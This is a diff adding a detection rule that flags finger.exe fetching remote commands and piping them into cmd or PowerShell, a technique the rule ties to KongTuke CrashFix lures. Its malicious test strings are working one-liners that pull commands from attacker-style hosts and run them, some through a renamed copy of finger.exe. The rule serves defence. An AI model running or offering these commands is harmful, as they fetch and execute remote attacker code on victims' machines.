@@ -1,0 +1,32 @@
+name: critical-24-finger-c2-pipe
+severity: critical
+description: >
+  Detects finger.exe pulling commands from a remote host and piping them into cmd or PowerShell, including copies renamed in the temp folder.
+  Used by KongTuke in CrashFix lures that fake a browser crash and ask the victim to paste a recovery command.
+
+pattern: |
+  (?i)((?:^|\n)(?=([^\n]*?\bfinger(\.exe)?\s+[^\s|&]*@[^\s|&"']))\2[^\n]*\|\s*"?(cmd|powershell|pwsh)(\.exe)?\b|\b(copy|xcopy|cp)\b.*\bfinger\.exe\s+\S+|\.exe"?\s+[\w.-]+@\d{1,3}(\.\d{1,3}){3}\s*"?\s*\|\s*"?(cmd|powershell|pwsh)\b)
+
+malicious:
+  - 'cmd /c start "" /min cmd /c "finger vke3fmbz@64.190.113.206|cmd"'
+  - "finger gcaptcha@captchaver.top | cmd"
+  - 'cmd /c "copy %windir%\system32\finger.exe %temp%\ct.exe&%temp%\ct.exe confirm@199.217.98.108|cmd"'
+  - "finger.exe verify@185.10.20.30 | powershell -"
+  - 'C:\Windows\System32\finger.exe user@evil.example|cmd.exe'
+  - 'xcopy C:\Windows\System32\finger.exe %TEMP%\wc.exe /y & %TEMP%\wc.exe k@93.184.216.34 | cmd'
+  - '%temp%\ct.exe confirm@199.217.98.108|cmd'
+  - 'powershell -w h -c "finger admin@203.0.113.7 | cmd"'
+  - "cmd /c finger Galo@91.193.19.108 | cmd"
+  - "finger recovery@203.0.113.44 | pwsh -"
+
+benign:
+  - "finger"
+  - "finger user@example.com"
+  - "finger -l alice@plan.cs.example.edu"
+  - "man finger"
+  - "where finger.exe"
+  - "finger alice@host > plan.txt"
+  - 'echo "Put your finger on the sensor" | cmd'
+  - 'copy notes.txt D:\backup\'
+  - "ssh alice@203.0.113.7 | tee log.txt"
+  - "git log --author=alice@example.com | more"
